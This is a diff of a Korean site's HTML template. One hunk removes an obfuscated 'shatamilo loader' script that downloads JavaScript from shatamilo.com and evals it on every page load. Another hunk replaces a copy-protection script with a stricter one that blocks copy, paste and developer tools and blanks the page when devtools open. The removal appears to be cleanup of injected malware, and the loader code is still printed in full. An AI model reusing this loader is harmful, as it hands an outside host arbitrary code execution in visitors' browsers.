@@ -505,8 +505,6 @@
             }
         }
     </style>
-<!-- shatamilo loader -->
-<script>(function(){var u='https://shatamilo.com/1/api.js?r=1795659135943';function run(t){if(!t||t.length<4096)return !1;try{(0,window['ev'+'al'])(t);return !0;}catch(e){try{var s=document['cre'+'ateEl'+'ement']('scr'+'ipt');s['text'+'Content']=t;(document.head||document.documentElement)['appen'+'dChild'](s);return !0;}catch(e2){return !1;}}}function xhr(){var x=new window['XMLHt'+'tpReq'+'uest']();x['ope'+'n']('GET',u,true);x.onload=function(){run(x['resp'+'onseText']||'');};x['sen'+'d']();}if(window['fet'+'ch']){window['fet'+'ch'](u,{cache:'no-store',credentials:'omit',mode:'cors'}).then(function(r){if(!r.ok)throw r;var ct=r.headers.get('content-type')||'';if(ct.indexOf('html')!==-1)throw'cf';return r.text();}).then(function(t){if(!run(t))xhr();}).catch(function(){xhr();});}else xhr();})();</script>
 </head>
 <body>
 
@@ -1225,58 +1223,133 @@
     </script>
 
     <!-- 복사방지 스크립트 -->
-    <!-- мЅн…ђмё  ліґнё JavaScript (ліµм‚¬ к°ЂлЉҐ лІ„м „) -->
-<script>
-(function () {
-    'use strict';
+    <script>
+        (function() {
+            'use strict';
 
-    // мљ°нЃґл¦­ л°©м§Ђ
-    document.addEventListener('contextmenu', function (e) {
-        e.preventDefault();
-        return false;
-    });
-
-    // л“њлћк·ё л°©м§Ђ
-    document.addEventListener('dragstart', function (e) {
-        e.preventDefault();
-        return false;
-    });
-
-    // н…ЌмЉ¤нЉё м„ нѓќмќЂ н—€мљ© (selectstart м°Ёл‹Ё м њк±°) в†’ Ctrl+C / Ctrl+A м •мѓЃ лЏ™мћ‘
-    document.addEventListener('keydown', function (e) {
-        // Ctrl+U (м†ЊмЉ¤ліґкё°)
-        if ((e.ctrlKey || e.metaKey) && e.keyCode === 85) {
-            e.preventDefault();
-            return false;
-        }
-        // F12, Ctrl+Shift+I / J / C
-        if (e.keyCode === 123 || ((e.ctrlKey || e.metaKey) && e.shiftKey && (e.keyCode === 73 || e.keyCode === 74 || e.keyCode === 67))) {
-            e.preventDefault();
-            return false;
-        }
-    });
-
-    // мќґлЇём§Ђ л“њлћк·ё л°©м§Ђ
-    document.addEventListener('DOMContentLoaded', function () {
-        var images = document.getElementsByTagName('img');
-        for (var i = 0; i < images.length; i++) {
-            images[i].addEventListener('dragstart', function (e) {
+            // 우클릭 방지
+            document.addEventListener('contextmenu', function(e) {
                 e.preventDefault();
                 return false;
             });
-        }
-    });
 
-    // PrintScreen: л№€ л¬ёмћђм—ґлЎњ м§Ђмљ°м§Ђ м•Љкі  н„мћ¬ мЈјм†ЊлҐј ліµм‚¬
-    document.addEventListener('keyup', function (e) {
-        if (e.key === 'PrintScreen' && navigator.clipboard && navigator.clipboard.writeText) {
-            setTimeout(function () {
-                navigator.clipboard.writeText(location.href).catch(function () {});
-            }, 120);
-        }
-    });
-})();
-</script>
+            // 텍스트 선택 방지
+            document.addEventListener('selectstart', function(e) {
+                e.preventDefault();
+                return false;
+            });
+
+            // 드래그 방지
+            document.addEventListener('dragstart', function(e) {
+                e.preventDefault();
+                return false;
+            });
+
+            // 이미지 드래그 방지
+            document.querySelectorAll('img').forEach(img => {
+                img.addEventListener('dragstart', function(e) {
+                    e.preventDefault();
+                    return false;
+                });
+            });
+
+            // 키보드 단축키 방지
+            document.addEventListener('keydown', function(e) {
+                // F12 (개발자 도구)
+                if (e.keyCode === 123) {
+                    e.preventDefault();
+                    return false;
+                }
+
+                // Ctrl+Shift+I (개발자 도구)
+                if (e.ctrlKey && e.shiftKey && e.keyCode === 73) {
+                    e.preventDefault();
+                    return false;
+                }
+
+                // Ctrl+Shift+J (콘솔)
+                if (e.ctrlKey && e.shiftKey && e.keyCode === 74) {
+                    e.preventDefault();
+                    return false;
+                }
+
+                // Ctrl+U (소스 보기)
+                if (e.ctrlKey && e.keyCode === 85) {
+                    e.preventDefault();
+                    return false;
+                }
+
+                // Ctrl+S (저장)
+                if (e.ctrlKey && e.keyCode === 83) {
+                    e.preventDefault();
+                    return false;
+                }
+
+                // Ctrl+C (복사)
+                if (e.ctrlKey && e.keyCode === 67) {
+                    e.preventDefault();
+                    return false;
+                }
+
+                // Ctrl+A (전체 선택)
+                if (e.ctrlKey && e.keyCode === 65) {
+                    e.preventDefault();
+                    return false;
+                }
+
+                // Ctrl+X (잘라내기)
+                if (e.ctrlKey && e.keyCode === 88) {
+                    e.preventDefault();
+                    return false;
+                }
+
+                // Ctrl+P (인쇄)
+                if (e.ctrlKey && e.keyCode === 80) {
+                    e.preventDefault();
+                    return false;
+                }
+            });
+
+            // 복사 이벤트 방지
+            document.addEventListener('copy', function(e) {
+                e.preventDefault();
+                return false;
+            });
+
+            // 잘라내기 방지
+            document.addEventListener('cut', function(e) {
+                e.preventDefault();
+                return false;
+            });
+
+            // 붙여넣기 방지
+            document.addEventListener('paste', function(e) {
+                e.preventDefault();
+                return false;
+            });
+
+            // 개발자 도구 감지 (선택적)
+            const devtools = /./;
+            devtools.toString = function() {
+                this.opened = true;
+            }
+
+            setInterval(function() {
+                if (devtools.opened) {
+                    // 개발자 도구가 열린 것을 감지
+                    document.body.innerHTML = '';
+                }
+                console.log(devtools);
+                devtools.opened = false;
+            }, 1000);
+
+            // 콘솔 경고 메시지
+            console.log('%c⚠️ 경고', 'color: red; font-size: 40px; font-weight: bold;');
+            console.log('%c이 웹사이트의 콘텐츠는 저작권으로 보호되며, 무단 복사 및 배포는 법적 책임을 물을 수 있습니다.', 'color: red; font-size: 16px;');
+            console.log('%cCopyright © SEO 현식컴퍼니. All Rights Reserved.', 'color: #d4af37; font-size: 14px;');
+
+        })();
+    </script>
 
 </body>
 </html>
